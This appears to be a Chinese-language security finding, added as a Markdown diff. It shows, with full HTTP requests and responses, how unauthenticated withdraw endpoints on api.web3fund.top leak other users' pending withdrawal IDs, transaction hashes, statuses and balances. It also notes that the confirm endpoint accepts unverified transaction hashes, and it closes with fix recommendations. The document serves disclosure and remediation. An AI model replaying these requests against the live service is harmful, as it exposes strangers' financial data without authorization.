@@ -1,0 +1,175 @@
+# api.web3fund.top 提现单「状态 + 链上绑定关系」零鉴权读取
+
+关联同族（不要重复造）：
+- `web3fund-sell-withdraw-signature-unauth-oracle`（id 643）：签名预言机总览，withdraw 侧只证到
+  零余额 400 `No withdrawable amount` 与 `scope=wealth` 500 回显表结构，末尾提过
+  「有可签内容时会 400 + `status:CONFIRM_TIMEOUT`」但未展开。
+- `web3fund-withdraw-signature-chain-executable-oracle`（id 771）：对真实可提现用户签出的授权
+  可在链上 `eth_call` 执行。
+本条补的是**第三种回显语义**与 **confirm 端点的查找 oracle**：当该地址**已存在一张未完成提现单**
+时，signature 端点不再签发，而是把这张单的 requestId / txHash / status 回显给任何匿名调用者。
+
+## 0. 一句话
+
+`POST /api/withdraw/signature` 在「该 user+scope 已有 pending withdraw_request」时，把数据库里那张单的
+`requestId`（32 字节）、绑定的 `txHash`、`status` 原样放进 400 错误体；`POST /api/withdraw/confirm`
+以 `(user, scope, requestId)` 三元组查单，用「已绑定另一个 txHash」/「不存在」两种响应即可二分确认
+某张单是否存在及其绑定关系。全程无 Cookie / Token / Authorization。
+
+危害止点：requestId 是 256-bit 不可猜，读到的只是「存在性 + 状态 + 链上哈希」，未见可据此改账、
+改单或提走资金。属 low 级信息面暴露，但它把提现队列的内部状态变成匿名可查。
+
+## 1. 前置条件
+
+- `https://api.web3fund.top` 可达（`h5.web3fund.top` 只是静态壳，不要打错）
+- 一个 0x + 40 hex 地址；**该地址在该 scope 下存在一张未完成的 withdraw_request**
+- 无需账号、会话、Cookie、Token、签名头
+- `curl --noproxy '*'`：本地代理会改回包 / 触发 TLS 重置，造成假阴性
+
+## 2. 步骤 0：确认目标地址有提现活动（基线，别省）
+
+```http
+GET /api/user/<ADDR>/claimable?scope=wealth HTTP/1.1
+Host: api.web3fund.top
+Accept: application/json
+```
+
+```json
+HTTP 200
+{"amount":"57.9975","pendingReviewUsdtAmount":"97.0425","scope":"wealth"}
+```
+
+`pendingReviewUsdtAmount > 0` 说明该账户有正在审核/挂起的金额，是后面能读到提现单的前提。
+另外这一步本身也是零鉴权读他人财务数据的证据（见 id 645）。
+
+## 3. 步骤 1：零鉴权读出他人待确认提现单（核心）
+
+```http
+POST /api/withdraw/signature HTTP/1.1
+Host: api.web3fund.top
+Content-Type: application/json
+
+{"user":"<ADDR>","scope":"wealth"}
+```
+
+```json
+HTTP 400
+{
+  "success": false,
+  "requestId": "0x<32 字节 hex>",
+  "scope": "wealth",
+  "error": "Existing withdraw transaction pending confirmation",
+  "txHash": "0x1111111111111111111111111111111111111111111111111111111111111111",
+  "status": "CONFIRM_TIMEOUT"
+}
+```
+
+判据：响应体同时含 `requestId` + `txHash` + `status`，即证明这张单真实存在于库，且其链上绑定关系
+被匿名读出。本例 `txHash` 是字面量全 1（`0x1111…1111`，64 个 1），`status=CONFIRM_TIMEOUT`。
+
+> 说明：实测抓到的 requestId 形如 `0xcff401…6a37`（32 字节）。归档时对中段做过脱敏，
+> 复现时直接用目标当下回显的值，不要照抄历史值。
+
+三种回显语义要分清（同一端点，取决于该 user+scope 的状态）：
+
+| 回显 | 含义 |
+|---|---|
+| 200 + usdtAmount/minUsdtAmountOut/nonce/deadline/requestId/signature | 该地址有可提现额且无挂起单 → 正常签发（见 id 771） |
+| 400 `No withdrawable amount` | 该地址没有可提现额 |
+| 400 `Existing withdraw transaction pending confirmation` + requestId/txHash/status | **本条**：已有挂起单，泄露其状态与链上绑定 |
+| 500 `insert into withdraw_request (…)` | 落库异常原文回显（见 id 643） |
+
+## 4. 步骤 2：阴性基线（必做）
+
+```http
+POST /api/withdraw/confirm HTTP/1.1
+Host: api.web3fund.top
+Content-Type: application/json
+
+{"user":"<ADDR>","scope":"wealth","requestId":"0x<随机 32 字节>","txHash":"0x0000000000000000000000000000000000000000000000000000000000000000"}
+```
+
+```json
+HTTP 400
+{"success": false, "error": "No confirmable withdraw request"}
+```
+
+## 5. 步骤 3：阳性 —— 用步骤 1 的 requestId 回灌
+
+```http
+POST /api/withdraw/confirm HTTP/1.1
+Host: api.web3fund.top
+Content-Type: application/json
+
+{"user":"<ADDR>","scope":"wealth","requestId":"0x<步骤1 的真实值>","txHash":"0x0000…0000"}
+```
+
+```json
+HTTP 400
+{
+  "requestId": "0x<真实值>",
+  "txHash": "0x1111…1111",
+  "status": "CONFIRM_TIMEOUT",
+  "success": false,
+  "error": "Withdraw request already bound to another txHash"
+}
+```
+
+判定成立的理由：随机 requestId 只回 `No confirmable withdraw request`，真实 requestId 回显
+该单已绑定的 txHash 与 status，两者响应体可区分 ⇒ 提现单真实存在且状态/绑定关系可被非预期读取。
+（这是只读二分，不构成"确认打款"操作；不要改造成能推进状态机的请求。）
+
+## 6. 步骤 4：证明查找键是三元组
+
+同一真实 requestId：
+- 换 `user` 为另一个地址 → `No confirmable withdraw request`
+- 换 `scope=all` → `No confirmable withdraw request`
+
+只有 `(user, scope, requestId)` 三者同时对上才命中 ⇒ 服务端以三元组定位 withdraw_request，
+不是全局按 requestId 查（所以也无法用一个 requestId 跨账户探测）。
+
+## 7. 旁证：confirm 不校验链上回执（历史流量，未本轮复现）
+
+平台已抓流量 `1794283819-3990`（Date: 2026-11-10 04:10:15）中，另一地址
+（`0x141f…a990`）+ `txHash=0x0000…0000` 调 confirm 得到：
+
+```json
+HTTP 200 {"success":true, "status":"TX_SUBMITTED", "message":"Withdraw transaction receipt not found yet"}
+```
+
+即服务端**不查链上回执**就把调用方给的 txHash 绑定并推进状态。这条只作旁证与后续复测方向
+（本轮未在自己的请求里复现，避免动他人单据）。若能在自有探针账户上复现，可升级为
+「状态机可被他人推进」的独立条目。
+
+## 8. 影响与边界
+
+- 泄露：他人提现单的 requestId、绑定 txHash、状态（含 CONFIRM_TIMEOUT/TX_SUBMITTED 等）
+- 不可做（本轮已验证的止点）：requestId 不可猜（256-bit）、改账未发生
+  （同地址 claimable 57.9975→57.9975、pendingReview 97.0425→97.0425 前后一致）
+- 组合价值：为「提现队列对账」提供外部可观测面；也能验证某笔提现在后端是否已进入推进态。
+
+## 9. 判据速查
+
+| 观察 | 结论 |
+|---|---|
+| `claimable?scope=wealth` 匿名 200 且 pendingReview>0 | 该账户有挂起提现，值得打 signature 端点 |
+| signature 400 + requestId/txHash/status | 他人提现单状态被零鉴权读出（本条） |
+| confirm 随机 requestId → `No confirmable withdraw request` | 阴性基线 |
+| confirm 真实 requestId → `already bound to another txHash` + 回显 | 阳性，查找 oracle 成立 |
+| 换 user / 换 scope → 退回不存在 | 查找键 = (user, scope, requestId) |
+| 400 `No withdrawable amount` | 地址没余额，**不是**接口修好 |
+| 200 + signature | 无挂起单，走的是签发分支 |
+
+## 10. 修复建议
+
+- `/api/withdraw/signature`、`/api/withdraw/confirm` 两个端点都做身份绑定：从会话/Token 取 user，
+  忽略请求体的 `user`；未登录直接 401。
+- 错误信息收敛：不要回显 requestId/txHash/status，统一 `{"success":false,"error":"request rejected"}`。
+- confirm 必须校验 txHash 的链上回执（receipt.status、from/to、金额、事件），否则任何人都能绑定假哈希。
+- 对「按 user 查挂起单」加频率限制与审计。
+
+## 11. 来源
+
+- 目标：`https://api.web3fund.top`（`h5.web3fund.top` 为前端壳），自研业务，无 CVE
+- 验证：task#198 / finding#572，2026-11-11T01:22Z 本机 curl 实测；
+  历史对照流量 id 1794281836-8018（2026-11-10 03:37:15）、1794283819-3990（04:10:15）
